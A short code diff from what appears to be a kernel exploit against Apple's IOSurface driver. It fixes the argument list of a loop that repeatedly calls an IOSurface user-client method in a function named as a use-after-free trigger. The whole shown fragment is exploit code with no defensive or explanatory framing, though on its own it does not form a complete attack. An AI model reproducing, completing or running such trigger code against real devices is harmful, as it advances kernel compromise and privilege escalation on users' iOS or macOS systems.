@@ -306,9 +306,9 @@ int iosurface_uaf_trigger(void)
         for (int j = 0; j < 50; j++) {
             kern_return_t kr = IOConnectCallAsyncMethod(
                 g_iosurface_connect, 17,
-                MACH_PORT_NULL, 0,
+                MACH_PORT_NULL, NULL, 0,
                 NULL, 0, NULL, 0,
-                NULL, 0, NULL, 0
+                NULL, NULL, NULL, NULL
             );
             (void)kr;
         }
